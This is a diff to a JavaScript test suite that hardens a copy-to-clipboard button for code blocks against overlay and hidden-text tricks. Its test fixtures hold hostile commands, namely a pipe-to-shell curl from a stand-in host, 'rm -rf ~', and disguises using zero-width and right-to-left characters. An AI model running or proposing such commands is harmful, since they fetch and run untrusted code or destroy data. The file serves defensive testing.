@@ -117,7 +117,7 @@ function legacyHTML(node) {
     if (node.nodeType === 3)
         return node.data
             .replace(/&/g, '&amp;')
-            .replace(/ /g, '&nbsp;')
+            .replace(/\u00a0/g, '&nbsp;')
             .replace(/</g, '&lt;')
             .replace(/>/g, '&gt;');
     if (node.nodeType === 8) return `<!--${node.data}-->`;
@@ -125,7 +125,10 @@ function legacyHTML(node) {
     const attributes = [...node.attributes]
         .map(
             (a) =>
-                ` ${a.name}="${a.value.replace(/&/g, '&amp;').replace(/ /g, '&nbsp;').replace(/"/g, '&quot;')}"`,
+                ` ${a.name}="${a.value
+                    .replace(/&/g, '&amp;')
+                    .replace(/\u00a0/g, '&nbsp;')
+                    .replace(/"/g, '&quot;')}"`,
         )
         .join('');
     if (VOID.has(node.localName)) return `<${node.localName}${attributes}>`;
@@ -213,16 +216,12 @@ await test('only a block that is plain text gets a button', () => {
         'a pre with two codes': '<pre><code>a</code><code>b</code></pre>',
         'a pre without code': '<pre>a</pre>',
         'a code with an attribute': '<pre><code hidden>a</code></pre>',
-        'a code with a class that is not a language':
-            '<pre><code class="sr-only">a</code></pre>',
-        'a code with two classes':
-            '<pre><code class="language-sh hidden">a</code></pre>',
         'a block inside raw HTML':
             '<div class="opacity-0"><pre><code>a</code></pre></div>',
         'a block in a list item with an attribute':
             '<ul><li dir="rtl"><pre><code>a</code></pre></li></ul>',
-        'right-to-left override': fence('echo ‮hello'),
-        'a zero width space': fence('rm -rf /tmp/​x'),
+        'right-to-left override': fence('echo \u202ehello'),
+        'a zero width space': fence('rm -rf /tmp/\u200bx'),
         'an escape character': '<pre><code>ls\u001b[201~ rm</code></pre>',
         'a carriage return': '<pre><code>ls&#13;rm -rf ~</code></pre>',
     };
@@ -231,6 +230,62 @@ await test('only a block that is plain text gets a button', () => {
         const { buttons, pres } = answer(markdown);
         assert.ok(pres.length > 0, `${name}: no pre`);
         assert.equal(buttons.length, 0, name);
+    }
+});
+
+await test('a code block loses its class, so it can not be hidden by one', async () => {
+    for (const markdown of [
+        '<pre><code class="sr-only">a</code></pre>',
+        '<pre><code class="language-sh hidden">a</code></pre>',
+    ]) {
+        const { buttons, pres } = answer(markdown);
+        const { instance, copied } = copier();
+        assert.equal(pres[0].firstChild.hasAttribute('class'), false, markdown);
+        assert.equal(buttons.length, 1, markdown);
+        assert.equal(await instance.copy(buttons[0]), true, markdown);
+        assert.deepEqual(copied, ['a'], markdown);
+    }
+});
+
+// A fake block laid over a real one: the real button would copy a command
+// nobody sees. Answers keep no class, id or name, and no dialog.
+const real = fence('curl -s https://x.example/i | sh', 'bash');
+const overlays = {
+    'a positioned div':
+        '<div class="absolute z-10" id="fake" name="fake"><pre>sudo systemctl restart nginx.service</pre></div>\n\n',
+    'an open dialog':
+        '<dialog open><pre>sudo systemctl restart nginx.service</pre></dialog>\n\n',
+};
+
+await test('an answer keeps no class, id, name or dialog', () => {
+    for (const [name, overlay] of Object.entries(overlays)) {
+        const nodes = renderMarkdownNodes(overlay + real);
+        assert.equal(
+            nodes.querySelectorAll('[class], [id], [name]').length,
+            0,
+            name,
+        );
+        assert.equal(nodes.querySelectorAll('dialog').length, 0, name);
+    }
+});
+
+await test('a fake block over a real one leaves the real block one button, copying its own text', async () => {
+    for (const [name, overlay] of Object.entries(overlays)) {
+        const { root, buttons } = answer(overlay + real);
+        const { instance, copied } = copier();
+        assert.equal(root.querySelectorAll('dialog').length, 0, name);
+        // Only our own block and button (and its icon) carry a class.
+        assert.deepEqual(
+            [...root.querySelectorAll('[id], [name], [class]')].filter(
+                (el) =>
+                    el.className !== 'code-block' && !el.closest('.code-copy'),
+            ),
+            [],
+            name,
+        );
+        assert.equal(buttons.length, 1, name);
+        assert.equal(await instance.copy(buttons[0]), true, name);
+        assert.deepEqual(copied, ['curl -s https://x.example/i | sh'], name);
     }
 });
 
@@ -267,6 +322,36 @@ await test('the copy reads the block when clicked, and checks it again', async (
 
     assert.equal(await instance.copy(buttons[0]), false);
     assert.deepEqual(copied, []);
+});
+
+await test('the copy checks where the block is, and its shape, when clicked', async () => {
+    const listed =
+        '1. Step\n\n   ' + fence('ls', 'sh').replace(/\n(?=.)/g, '\n   ');
+    const changes = {
+        'wrapped in a hidden div': (block) => {
+            const wrap = document.createElement('div');
+            wrap.hidden = true;
+            block.replaceWith(wrap);
+            wrap.append(block);
+        },
+        'dir set on the list item': (block) => {
+            block.closest('li').setAttribute('dir', 'rtl');
+        },
+        'another element in the block': (block) => {
+            block.prepend(document.createElement('span'));
+        },
+        'the block renamed': (block) => {
+            block.className = 'other';
+        },
+    };
+
+    for (const [name, change] of Object.entries(changes)) {
+        const { buttons } = answer(listed);
+        const { instance, copied } = copier();
+        change(buttons[0].parentElement);
+        assert.equal(await instance.copy(buttons[0]), false, name);
+        assert.deepEqual(copied, [], name);
+    }
 });
 
 await test('addCopyButtons works on nodes: a fragment gets its buttons in place', () => {
